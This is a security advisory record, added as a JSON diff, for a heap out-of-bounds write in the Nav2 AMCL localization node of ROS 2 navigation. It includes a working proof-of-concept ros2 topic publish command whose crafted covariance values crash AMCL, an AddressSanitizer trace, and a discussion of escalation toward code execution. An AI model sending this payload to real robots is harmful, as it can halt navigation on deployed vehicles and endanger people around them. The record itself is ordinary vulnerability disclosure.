@@ -1,0 +1,755 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-mgj5-g2p6-gc5x",
+  "modified": "2026-02-12T19:03:05Z",
+  "published": "2026-02-12T19:03:05Z",
+  "aliases": [
+    "CVE-2026-26011"
+  ],
+  "summary": "Critical Heap Out-of-bounds Access in `pf_cluster_stats()` via Malicious /initialpose Covariance -- Potential Remote Code Execution",
+  "details": "### Summary\r\nA critical heap out-of-bounds write vulnerability exists in Nav2 AMCL's particle filter clustering logic. By publishing a single crafted geometry_msgs/PoseWithCovarianceStamped message with extreme covariance values to the /initialpose topic, an unauthenticated attacker on the same ROS 2 DDS domain can trigger a negative index write (set->clusters[-1]) into heap memory preceding the allocated buffer. In Release builds, the sole boundary check (assert) is compiled out, leaving zero runtime protection. This primitive allows controlled corruption of the heap chunk metadata(at least the size of the heap chunk where the set->clusters is in is controllable by the attacker), potentially leading to further exploitation. At minimum, it provides a reliable single-packet denial of service that kills localization and halts all navigation.\r\n\r\n### Details\r\n\r\nThe vulnerability is a two-stage failure chain that converts attacker-controlled topic data into a heap underflow primitive:\r\n\r\nStage 1 — Undefined Behavior produces inconsistent kd-tree keys:\r\n\r\nTo be honest, I don't understand quite well how this part works, since this bug is triggered when fuzzing. I think its just like sending huge covariance values will cause the Gaussian sampling to behave inaccurately, and cause the ` pf_kdtree_find_node` failure. The `pf_kdtree_find_node` returns null and the `pf_kdtree_get_cluster` returns -1.\r\n\r\nHere is the explanation given by Claude Opus:\r\n\r\nExtreme covariance values (e.g., `cov[35]` ≈ 1.58e16 → σ_yaw ≈ 1.26×10⁸ rad) injected via `/initialpose` are passed directly into `pf_init()` (nav2_amcl/src/pf/pf.c) without any sanitization or clamping. The Gaussian sampler produces particle poses with astronomically large values. These are then converted to kd-tree integer keys via:\r\n```c\r\nkey[i] = floor(pose.v[i] / self->size[i]);  // pf_kdtree.c\r\n```\r\nWhen the double result of floor() exceeds INT_MAX/INT_MIN, the cast to int is undefined behavior per C/C++ standard (§6.3.1.4). Crucially, the compiler is free to produce different concrete values for the same logical input across different call sites or optimization contexts. This means the key computed during `pf_kdtree_insert()` can differ from the key computed during `pf_kdtree_get_cluster()` for the same particle, causing the lookup to fail.\r\n\r\nStage 2 — Unchecked negative index enables heap OOB write:\r\n\r\npf_kdtree_get_cluster() (nav2_amcl/src/pf/pf_kdtree.c) returns -1 when node == NULL:\r\n```c\r\nif (node == NULL)\r\n  return -1;\r\n```\r\n\r\nIn pf_cluster_stats() (nav2_amcl/src/pf/pf.c), the returned index is guarded only by:\r\n```c\r\nidx = pf_kdtree_get_cluster(set->kdtree, sample->pose);\r\n    assert(cidx >= 0);\r\n    if (cidx >= set->cluster_max_count) {\r\n      continue;\r\n    }\r\n    if (cidx + 1 > set->cluster_count) {\r\n      set->cluster_count = cidx + 1;\r\n    }\r\n```\r\n**In the release mode, the assert(cidx >= 0);  is not present, thus cidx can be -1 when reaching the subsequent code.**\r\n\r\nWhen `cidx` == -1, `set->clusters + (-1)` points to memory immediately before the heap-allocated clusters array. The subsequent writes to `cluster->count`, `cluster->weight`, `cluster->m[]`, and `cluster->c[][]` corrupt whatever heap data resides at that address.\r\n\r\nPlease note that the attacker is able to at least the size of the allocated heap chunk, causing further and stronger exploitation primitives and might eventually lead to RCE. (heap primitives are quite strong)\r\n\r\n### PoC\r\nLaunch the navigation2 program with the script below\r\n\r\n```sh\r\n#!/bin/bash\r\nexport ASAN_OPTIONS=halt_on_error=0:new_delete_type_mismatch=0:detect_leaks=0:log_path=asan:detect_odr_violation=0\r\n\r\nsource install/setup.bash\r\nexport LDS_MODEL=LDS-02\r\nexport TURTLEBOT3_MODEL=waffle_pi\r\nexport GAZEBO_MODEL_PATH=$GAZEBO_MODEL_PATH:/opt/ros/humble/share/turtlebot3_gazebo/models\r\nexport ROS_DOMAIN_ID=30\r\nexport ROSDISTRO_INDEX_URL=https://mirrors.tuna.tsinghua.edu.cn/rosdistro/index-v4.yaml\r\nros2 launch nav2_bringup tb3_simulation_launch.py headless:=True use_rviz:=False use_composition:=False\r\n```\r\n\r\nThen use this PoC to trigger:\r\n\r\n```sh\r\n#!/usr/bin/env bash\r\n\r\nexport ASAN_OPTIONS=halt_on_error=0:new_delete_type_mismatch=0:detect_leaks=0:log_path=asan:detect_odr_violation=0\r\nsource ./install/setup.bash\r\nexport LDS_MODEL=LDS-02\r\nexport TURTLEBOT3_MODEL=waffle_pi\r\nexport ROS_DOMAIN_ID=30\r\nexport ROSDISTRO_INDEX_URL=https://mirrors.tuna.tsinghua.edu.cn/rosdistro/index-v4.yaml\r\n\r\nros2 topic pub /initialpose geometry_msgs/PoseWithCovarianceStamped \"\r\nheader:\r\n  frame_id: map\r\n  stamp:\r\n    sec: 0\r\n    nanosec: 0\r\npose:\r\n  pose:\r\n    position:\r\n      x: 0\r\n      y: 2\r\n      z: 0.0\r\n    orientation:\r\n      x: 0.0\r\n      y: 0.0\r\n      z: -0.0011597551315452258\r\n      w: -0.99999932748379128\r\n  covariance:\r\n    - 57647175600963584\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 57647175600963584\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 0\r\n    - 15804300500601144\r\n\" -1\r\n\r\n\r\n```\r\n\r\nExpected result: AMCL crashes immediately or within seconds. Under AddressSanitizer (ASAN_OPTIONS=halt_on_error=0), heap-buffer-overflow is reported.\r\n\r\nHere is my ASAN report:\r\n\r\n==2718878==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x532000000758 at pc 0x79e11e24f214 bp 0x7ffdf67b0450 sp 0x7ffdf67b0448\r\nREAD of size 8 at 0x532000000758 thread T0\r\n    #0 0x79e11e24f213 in pf_cluster_stats /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/pf/pf.c:521:21\r\n    #1 0x79e11e24da49 in pf_init /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/pf/pf.c:158:3\r\n    #2 0x79e11d9a4d8e in nav2_amcl::AmclNode::handleInitialPose(geometry_msgs::msg::PoseWithCovarianceStamped_<std::allocator<void>>&) /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/amcl_node.cpp:636:3\r\n    #3 0x79e11d9a3898 in nav2_amcl::AmclNode::initialPoseReceived(std::shared_ptr<geometry_msgs::msg::PoseWithCovarianceStamped_<std::allocator<void>>>) /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/amcl_node.cpp:574:3\r\n    #4 0x5705cea3d3ea in nav2_amcl::AmclNodeFuzzable::fuzz_initialPoseReceived(std::shared_ptr<geometry_msgs::msg::PoseWithCovarianceStamped_<std::allocator<void>>>) /home/<username>/nav2_ws/install/nav2_amcl/include/nav2_amcl/amcl_node_fuzzable.hpp:55:11\r\n    #5 0x5705cea383e8 in main /home/<username>/nav2_ws/src/fuzz_harness/amcl_fuzz_harness.cpp:167:19\r\n    #6 0x79e11ae2a1c9 in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\r\n    #7 0x79e11ae2a28a in __libc_start_main csu/../csu/libc-start.c:360:3\r\n    #8 0x5705ce94c9a4 in _start (/home/<username>/nav2_ws/install/nav2_amcl_fuzz_harness/lib/nav2_amcl_fuzz_harness/amcl_fuzz_harness+0x399a4) (BuildId: 7e0f053eadce5e633a5782026a6199420eb2d2cb)\r\n\r\n0x532000000758 is located 168 bytes before 88000-byte region [0x532000000800,0x532000015fc0)\r\nallocated by thread T0 here:\r\n    #0 0x5705ce9e79dd in calloc (/home/<username>/nav2_ws/install/nav2_amcl_fuzz_harness/lib/nav2_amcl_fuzz_harness/amcl_fuzz_harness+0xd49dd) (BuildId: 7e0f053eadce5e633a5782026a6199420eb2d2cb)\r\n    #1 0x79e11e24cbc7 in pf_alloc /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/pf/pf.c:95:21\r\n    #2 0x79e11d982f7d in nav2_amcl::AmclNode::initParticleFilter() /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/amcl_node.cpp:1641:9\r\n    #3 0x79e11d982f7d in nav2_amcl::AmclNode::on_configure(rclcpp_lifecycle::State const&) /home/mimi/nav2_ws/src/navigation2/nav2_amcl/src/amcl_node.cpp:252:3\r\n    #4 0x79e11d126c0e in rclcpp_lifecycle::LifecycleNode::LifecycleNodeInterfaceImpl::execute_callback(unsigned int, rclcpp_lifecycle::State const&) const (/opt/ros/jazzy/lib/librclcpp_lifecycle.so+0x22c0e) (BuildId: 99992c0ddee933dfc36f0b88b132a10743bc76df)\r\n    #5 0x79e11d127014 in rclcpp_lifecycle::LifecycleNode::LifecycleNodeInterfaceImpl::change_state(unsigned char, rclcpp_lifecycle::node_interfaces::LifecycleNodeInterface::CallbackReturn&) (/opt/ros/jazzy/lib/librclcpp_lifecycle.so+0x23014) (BuildId: 99992c0ddee933dfc36f0b88b132a10743bc76df)\r\n    #6 0x79e11d127bd0 in rclcpp_lifecycle::LifecycleNode::LifecycleNodeInterfaceImpl::trigger_transition(unsigned char, rclcpp_lifecycle::node_interfaces::LifecycleNodeInterface::CallbackReturn&) (/opt/ros/jazzy/lib/librclcpp_lifecycle.so+0x23bd0) (BuildId: 99992c0ddee933dfc36f0b88b132a10743bc76df)\r\n    #7 0x79e11d127cf7 in rclcpp_lifecycle::LifecycleNode::LifecycleNodeInterfaceImpl::trigger_transition(unsigned char) (/opt/ros/jazzy/lib/librclcpp_lifecycle.so+0x23cf7) (BuildId: 99992c0ddee933dfc36f0b88b132a10743bc76df)\r\n    #8 0x5705cea34475 in nav2_amcl::AmclNodeFuzzable::bringupForFuzzing(bool, bool) /home/<username>/nav2_ws/install/nav2_amcl/include/nav2_amcl/amcl_node_fuzzable.hpp:181:29\r\n    #9 0x5705cea2e139 in initOnce(int, char**) /home/<username>/nav2_ws/src/fuzz_harness/amcl_fuzz_harness.cpp:109:16\r\n    #10 0x5705cea3702d in main /home/<username>/nav2_ws/src/fuzz_harness/amcl_fuzz_harness.cpp:124:3\r\n    #11 0x79e11ae2a1c9 in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\r\n    #12 0x79e11ae2a28a in __libc_start_main csu/../csu/libc-start.c:360:3\r\n    #13 0x5705ce94c9a4 in _start (/home/<username>/nav2_ws/install/nav2_amcl_fuzz_harness/lib/nav2_amcl_fuzz_harness/amcl_fuzz_harness+0x399a4) (BuildId: 7e0f053eadce5e633a5782026a6199420eb2d2cb)\r\n\r\nSUMMARY: AddressSanitizer: heap-buffer-overflow /home/<username>/nav2_ws/src/navigation2/nav2_amcl/src/pf/pf.c:521:21 in pf_cluster_stats\r\nShadow bytes around the buggy address:\r\n  0x532000000480: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x532000000500: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x532000000580: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x532000000600: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x532000000680: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n=>0x532000000700: fa fa fa fa fa fa fa fa fa fa fa[fa]fa fa fa fa\r\n  0x532000000780: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x532000000800: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\n  0x532000000880: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\n  0x532000000900: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\n  0x532000000980: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\nShadow byte legend (one shadow byte represents 8 application bytes):\r\n  Addressable:           00\r\n  Partially addressable: 01 02 03 04 05 06 07 \r\n  Heap left redzone:       fa\r\n  Freed heap region:       fd\r\n  Stack left redzone:      f1\r\n  Stack mid redzone:       f2\r\n  Stack right redzone:     f3\r\n  Stack after return:      f5\r\n  Stack use after scope:   f8\r\n  Global redzone:          f9\r\n  Global init order:       f6\r\n  Poisoned by user:        f7\r\n  Container overflow:      fc\r\n  Array cookie:            ac\r\n  Intra object redzone:    bb\r\n  ASan internal:           fe\r\n  Left alloca redzone:     ca\r\n  Right alloca redzone:    cb\r\n==2718878==ABORTING\r\n\r\n### Impact\r\nVulnerability class: CWE-787 (Out-of-bounds Write) / CWE-122 (Heap-based Buffer Overflow)\r\nSeverity: Critical\r\n\r\nRemote Code Execution (potential): The heap OOB write provides a deterministic negative-offset, multi-field write primitive with partially attacker-controlled data. Combined with heap grooming techniques feasible through ROS 2 message publishing, this can be escalated to overwrite vtable pointers or function pointers of adjacent heap objects, achieving arbitrary code execution with the privileges of the Nav2 process — typically running as root or a privileged user on robotic platforms.\r\n\r\nDenial of Service (confirmed): A single unauthenticated network packet reliably crashes the AMCL node, destroying localization. Continuous publishing causes persistent crash loops, rendering the robot unable to navigate. For autonomous vehicles, warehouse robots, and service robots, this translates to complete operational shutdown.\r\n\r\nScope of affected deployments: Nav2 is the dominant navigation framework across the ROS 2 ecosystem. Any robot running AMCL with default DDS configuration (no SROS2 authentication, no topic access control) is vulnerable.\r\n\r\nP.S. The issue #4307 also addresses the likewise problem. However, it seems the relavent PR submitted is not the right fix.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "costmap_queue"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "dwb_core"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "dwb_critics"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "dwb_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "dwb_plugins"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_amcl"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_behavior_tree"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_behaviors"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_bringup"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_bt_navigator"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_collision_monitor"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_common"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_constrained_smoother"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_core"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_costmap_2d"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_dwb_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_graceful_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_lifecycle_manager"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_loopback_sim"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_map_server"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_mppi_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_navfn_planner"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_planner"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_regulated_pure_pursuit_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_ros_common"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_rotation_shim_controller"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_route"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_rviz_plugins"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_simple_commander"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_smac_planner"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_smoother"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_system_tests"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_theta_star_planner"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_util"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_velocity_smoother"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_voxel_grid"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav2_waypoint_follower"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav_2d_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "nav_2d_utils"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "navigation2"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "opennav_docking"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "opennav_docking_bt"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "opennav_docking_core"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:lyrical",
+        "name": "opennav_following"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/ros-navigation/navigation2/security/advisories/GHSA-mgj5-g2p6-gc5x"
+    }
+  ]
+}
